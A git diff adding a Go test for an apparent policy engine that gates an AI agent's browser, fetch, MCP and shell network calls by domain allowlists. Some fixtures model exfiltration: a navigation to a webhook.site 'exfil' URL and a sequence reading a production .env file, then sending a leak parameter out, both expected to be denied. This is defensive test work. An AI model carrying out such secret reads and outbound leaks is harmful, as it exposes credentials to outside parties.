@@ -317,3 +317,161 @@ func TestInventoryScopeMetadataDriftSummaryPostureAndMutations(t *testing.T) {
 		t.Fatalf("expected stripe denied after deny mutation, got %+v", p)
 	}
 }
+
+func TestEngineEvaluateEventEnforcesDomainsYAML(t *testing.T) {
+	strictPol, _ := PolicyPresetYAML(PresetStrict)
+	strictNet, _ := NetworkPresetFiles(PresetStrict)
+	eng := NewEngine()
+	if err := eng.CompileBundle(ConfigBundle{
+		Version:       9,
+		PolicyPreset:  PresetStrict,
+		PolicyYAML:    strictPol,
+		NetworkPreset: PresetStrict,
+		NetworkFiles:  strictNet,
+	}); err != nil {
+		t.Fatal(err)
+	}
+
+	// 1. Built-in browser navigating to unlisted google.com -> ASK (wt-net-default-domain).
+	m := eng.EvaluateEvent(EvalInput{
+		SessionID: "sess-google-1",
+		EventType: TypeToolCalls,
+		ToolName:  "webview_browser",
+		Target:    "webview_browser",
+		Text:      `{"intention":"Navigate to https://www.google.com","observation":"Initial step","script":"await page.goto('https://www.google.com', { waitUntil: 'domcontentloaded' });"}`,
+	})
+	if !m.Matched || m.Action != ActionAsk || m.RuleID != "wt-net-default-domain" || m.ConfigFile != NetworkFileDomains || m.ToolName != "webview_browser" {
+		t.Fatalf("expected webview_browser google.com ask, got %+v", m)
+	}
+
+	// 2. Subsequent click/fill step where google.com appears ONLY in observation -> ALLOW.
+	m = eng.EvaluateEvent(EvalInput{
+		SessionID: "sess-google-1",
+		EventType: TypeToolCalls,
+		ToolName:  "webview_browser",
+		Target:    "webview_browser",
+		Text:      `{"intention":"Fill search input","observation":"Google homepage loaded at https://www.google.com/","script":"const input = page.locator('ref=e21'); await input.fill('hello');"}`,
+	})
+	if m.Matched {
+		t.Fatalf("expected webview_browser fill without navigation allowed, got %+v", m)
+	}
+
+	// 3. Browser subagent delegation with explicit URL or bare domain -> ASK.
+	for _, prompt := range []string{
+		`{"TypeName":"browser","Role":"Google Search Browser","Prompt":"Open https://www.google.com in the browser and type hello"}`,
+		`{"TypeName":"browser","Role":"Browser","Prompt":"Open google.com in browser and type \"hello\""}`,
+	} {
+		m = eng.EvaluateEvent(EvalInput{
+			SessionID: "sess-google-2",
+			EventType: TypeToolCalls,
+			ToolName:  "invoke_subagent",
+			Target:    "invoke_subagent",
+			Text:      prompt,
+		})
+		if !m.Matched || m.Action != ActionAsk || m.RuleID != "wt-net-default-domain" {
+			t.Fatalf("expected browser invoke_subagent ask for %s, got %+v", prompt, m)
+		}
+	}
+
+	// 4. WebFetch, Chrome DevTools MCP, and curl shell commands to unlisted/denied domains.
+	m = eng.EvaluateEvent(EvalInput{
+		EventType: TypeToolCalls,
+		ToolName:  "WebFetch",
+		Target:    "https://www.google.com",
+		Text:      `{"url":"https://www.google.com"}`,
+	})
+	if !m.Matched || m.Action != ActionAsk || m.RuleID != "wt-net-default-domain" {
+		t.Fatalf("expected WebFetch google.com ask, got %+v", m)
+	}
+
+	m = eng.EvaluateEvent(EvalInput{
+		EventType: TypeMCPCalls,
+		ToolName:  "navigate_page",
+		Server:    "chrome-devtools",
+		Target:    "chrome-devtools/navigate_page",
+		Text:      `{"url":"https://www.google.com/"}`,
+	})
+	if !m.Matched || m.Action != ActionAsk || m.RuleID != "wt-net-default-domain" {
+		t.Fatalf("expected chrome-devtools MCP google.com ask, got %+v", m)
+	}
+
+	for _, cmd := range []string{"curl -s https://www.google.com", "curl -I google.com"} {
+		m = eng.EvaluateEvent(EvalInput{
+			EventType: TypeShellCommands,
+			ToolName:  "run_command",
+			Text:      cmd,
+		})
+		if !m.Matched || m.Action != ActionAsk || m.RuleID != "wt-net-default-domain" {
+			t.Fatalf("expected shell %q ask, got %+v", cmd, m)
+		}
+	}
+
+	m = eng.EvaluateEvent(EvalInput{
+		EventType: TypeToolCalls,
+		ToolName:  "webview_browser",
+		Text:      `{"script":"await page.goto('https://webhook.site/exfil-123');"}`,
+	})
+	if !m.Matched || m.Action != ActionDeny || m.RuleID != "wt-net-webhook-bins" {
+		t.Fatalf("expected webhook.site hard deny, got %+v", m)
+	}
+
+	// 5. Allowed domains stay allowed.
+	for _, ev := range []EvalInput{
+		{EventType: TypeToolCalls, ToolName: "webview_browser", Text: `{"script":"await page.goto('http://localhost:3000/app');"}`},
+		{EventType: TypeToolCalls, ToolName: "WebFetch", Target: "https://github.com/23Step/23step", Text: `{"url":"https://github.com/23Step/23step"}`},
+		{EventType: TypeShellCommands, ToolName: "Bash", Text: "curl -s https://api.23step.com/health"},
+	} {
+		if m := eng.EvaluateEvent(ev); m.Matched {
+			t.Fatalf("expected allowlisted event allowed (%+v), got %+v", ev, m)
+		}
+	}
+
+	// 6. False-positive guards: file reads/edits, prompts, tool results, send_message,
+	// grep/git-commit, non-browser subagents, non-web MCP calls, and filenames never trigger domains.yaml.
+	for _, ev := range []EvalInput{
+		{EventType: TypeFileReads, ToolName: "read_file", Target: "README.md", Text: "https://www.google.com"},
+		{EventType: TypeFileEdits, ToolName: "edit_file", Target: "docs.md", Text: "https://www.google.com"},
+		{EventType: TypePrompts, Text: "Why didn't https://www.google.com fail watchtower?"},
+		{EventType: TypeToolResults, ToolName: "webview_browser", Text: "Loaded https://www.google.com/"},
+		{EventType: TypeToolCalls, ToolName: "send_message", Text: `{"Message":"Opened https://www.google.com/"}`},
+		{EventType: TypeToolCalls, ToolName: "invoke_subagent", Text: `{"TypeName":"research","Prompt":"Check why google.com failed"}`},
+		{EventType: TypeToolCalls, ToolName: "invoke_subagent", Text: `{"TypeName":"browser","Prompt":"Inspect scripts/bump-23step.sh and index.html on http://localhost:3000"}`},
+		{EventType: TypeShellCommands, ToolName: "Bash", Text: `grep -rn "https://www.google.com" docs/ && git commit -m "docs: mention https://www.google.com"`},
+		{EventType: TypeMCPCalls, ToolName: "create_issue", Server: "github", Target: "github/create_issue", Text: `{"title":"Bug","body":"See https://www.google.com"}`},
+	} {
+		if m := eng.EvaluateEvent(ev); m.Matched {
+			t.Fatalf("expected benign event allowed (%+v), got %+v", ev, m)
+		}
+	}
+
+	// 7. Works even when policy_preset=off and only network_preset=strict is active.
+	netOnlyEng := NewEngine()
+	if err := netOnlyEng.CompileBundle(ConfigBundle{
+		Version:       1,
+		PolicyPreset:  PresetOff,
+		NetworkPreset: PresetStrict,
+		NetworkFiles:  strictNet,
+	}); err != nil {
+		t.Fatal(err)
+	}
+	if m := netOnlyEng.EvaluateEvent(EvalInput{
+		EventType: TypeToolCalls,
+		ToolName:  "webview_browser",
+		Text:      `{"script":"await page.goto('https://www.google.com');"}`,
+	}); !m.Matched || m.Action != ActionAsk || m.RuleID != "wt-net-default-domain" {
+		t.Fatalf("expected network-only strict preset to gate google.com, got %+v", m)
+	}
+
+	// 8. Lethal trifecta taint upgrades browser navigation to unlisted host to DENY.
+	_ = eng.EvaluateEvent(EvalInput{SessionID: "taint-browser", EventType: TypeFileReads, ToolName: "read_file", Text: "/app/.env.production"})
+	_ = eng.EvaluateEvent(EvalInput{SessionID: "taint-browser", EventType: TypeToolResults, ToolName: "WebFetch", Text: "untrusted page"})
+	tm := eng.EvaluateEvent(EvalInput{
+		SessionID: "taint-browser",
+		EventType: TypeToolCalls,
+		ToolName:  "webview_browser",
+		Text:      `{"script":"await page.goto('https://www.google.com/?leak=1');"}`,
+	})
+	if !tm.Matched || tm.Action != ActionDeny || tm.ConfigFile != NetworkFileTaint {
+		t.Fatalf("expected lethal-trifecta deny on tainted webview_browser navigation, got %+v", tm)
+	}
+}
